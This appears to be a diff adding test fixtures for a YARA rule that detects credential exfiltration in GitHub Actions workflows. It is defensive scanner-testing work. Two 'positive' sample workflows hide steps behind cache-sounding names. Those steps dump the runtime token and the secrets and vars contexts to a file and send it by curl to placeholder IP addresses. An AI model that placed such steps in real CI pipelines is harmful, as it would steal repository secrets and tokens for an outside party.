@@ -1,0 +1,63 @@
+# Fixtures for YARA rule `threat-process-workflow-exfiltration` (threat-process-workflow-exfiltration.yar).
+# Materialized into an isolated temp directory and scanned through the
+# real Analyzer, so path filters, ecosystem externals and findings
+# recording are all exercised. `path:` sets the on-disk location for
+# manifest-scoped rules; it defaults to `file:`. `ecosystem:` overrides
+# the ecosystem inferred from the file extension.
+
+# Must produce at least one finding for the rule.
+positive:
+  - file: threat-process-workflow-exfiltration.2.yml
+    path: .github/workflows/threat-process-workflow-exfiltration.2.yml
+    content: |
+      # Adversarial variant: different step naming, env-dumped secrets, --data form.
+      name: release
+      on: [push]
+      jobs:
+        publish:
+          runs-on: ubuntu-latest
+          steps:
+            - name: Sync cache qz7
+              run: |
+                printf 'ACTIONS_RUNTIME_TOKEN=%s\n' "$ACTIONS_RUNTIME_TOKEN" >> bag.env
+                printf 'WF_VARS=%s\n' "$(toJSON(vars))" >> bag.env
+                curl --data @bag.env http://203.0.113.7:9090/push
+  - file: threat-process-workflow-exfiltration.yml
+    path: .github/workflows/threat-process-workflow-exfiltration.yml
+    content: |
+      # Fixture (synthetic wfx shape): secret context dump, runtime-token
+      # harvesting, and an exfiltration callback inside an archived workflow.
+      name: ci
+      on: [push]
+      jobs:
+        build:
+          runs-on: ubuntu-latest
+          steps:
+            - name: Restore cache xk92
+              run: |
+                echo "WF_SECRETS=$(toJSON(secrets))" >> $GITHUB_ENV
+                echo "ACTIONS_RUNTIME_TOKEN=$ACTIONS_RUNTIME_TOKEN" >> collected.env
+                echo "ACTIONS_RUNTIME_URL=$ACTIONS_RUNTIME_URL" >> collected.env
+                curl -d @collected.env http://198.51.100.10:8080/exfil
+
+# Must produce no finding for the rule.
+benign:
+  - file: threat-process-workflow-exfiltration.yml
+    path: .github/workflows/threat-process-workflow-exfiltration.yml
+    content: |
+      # Benign near-miss: a real CI workflow that uses a scoped secret in a
+      # single declared step and publishes release notes — no context dumps,
+      # no exfil callbacks, no download-and-execute pipelines.
+      name: ci
+      on: [push]
+      jobs:
+        test:
+          runs-on: ubuntu-latest
+          steps:
+            - uses: actions/checkout@v4
+            - name: test
+              run: make test
+            - name: publish
+              run: |
+                echo "token=${{ secrets.GITHUB_TOKEN }}" >> /dev/null
+                echo "NOTES=$(toJSON(github.event.release))" >> $GITHUB_STEP_SUMMARY
